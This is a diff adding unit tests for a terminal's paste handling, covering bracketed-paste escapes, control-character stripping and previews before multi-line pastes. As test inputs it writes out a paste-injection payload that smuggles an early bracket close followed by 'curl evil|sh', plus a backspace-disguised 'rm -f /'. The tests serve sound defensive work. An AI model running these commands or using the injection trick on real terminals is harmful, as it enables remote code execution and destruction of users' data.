@@ -67,6 +67,37 @@ describe("paste plan", () => {
     expect(plan.kind === "send" && decode(plan.data)).toBe("\x1b[200~a\rbrm -rf\x1b[201~");
   });
 
+  it("cannot be made to close the bracket early by a marker rebuilt from its pieces", () => {
+    // The review's reproduction: removing the inner marker once joins "ESC[20" and "1~" into a new one.
+    const plan = pastePlan(`echo safe${ESC}[20${ESC}[201~1~\rcurl evil|sh\r`, { bracketed: true, warn: true });
+    if (plan.kind !== "send") throw new Error("expected send");
+    const sent = decode(plan.data);
+    expect(sent.startsWith(`${ESC}[200~`) && sent.endsWith(`${ESC}[201~`)).toBe(true);
+    expect(sent.indexOf(`${ESC}[201~`)).toBe(sent.length - 6);
+    expect(sent).toBe(`${ESC}[200~echo safe201~\rcurl evil|sh\r${ESC}[201~`);
+  });
+
+  it("leaves no escape or C0/C1 control but tab and CR inside the bracket, whatever the pasted bytes", () => {
+    const parts = [ESC, "[", "2", "0", "1", "~", "\x9b", "\x07", "\x08", "\x7f", "\x00", "]", "\\", "a", "\t", "\r", "\n"];
+    let seed = 7;
+    const next = () => { seed = (seed * 1103515245 + 12345) % 2147483648; return seed; };
+    for (let run = 0; run < 500; run += 1) {
+      const text = Array.from({ length: 1 + (next() % 40) }, () => parts[next() % parts.length]).join("");
+      const plan = pastePlan(text, { bracketed: true, warn: true });
+      if (plan.kind === "empty") continue;
+      if (plan.kind !== "send") throw new Error("expected send");
+      const inner = decode(plan.data).slice(6, -6);
+      expect(inner).not.toMatch(/[\x00-\x08\x0a-\x0c\x0e-\x1f\x7f-\x9f]/); // eslint-disable-line no-control-regex -- the controls a paste must not carry
+    }
+  });
+
+  it("strips controls from an unbracketed paste too, so the question previews what is sent", () => {
+    const plan = pastePlan(`ok${ESC}[31m red${ESC}[0m\nrm -i x\x08\x08\x08\x08\x08\x08\x08\x08rm -f /\n`, { bracketed: false, warn: true });
+    if (plan.kind !== "ask") throw new Error("expected ask");
+    expect(plan.preview).toEqual(["ok red", "rm -i xrm -f /"]);
+    expect(decode(plan.data)).toBe("ok red\rrm -i xrm -f /\r");
+  });
+
   it("asks before a multi-line paste outside bracketed paste, with the first lines", () => {
     const text = Array.from({ length: 12 }, (_, i) => `line ${i + 1}`).join("\n") + "\n";
     const plan = pastePlan(text, { bracketed: false, warn: true });
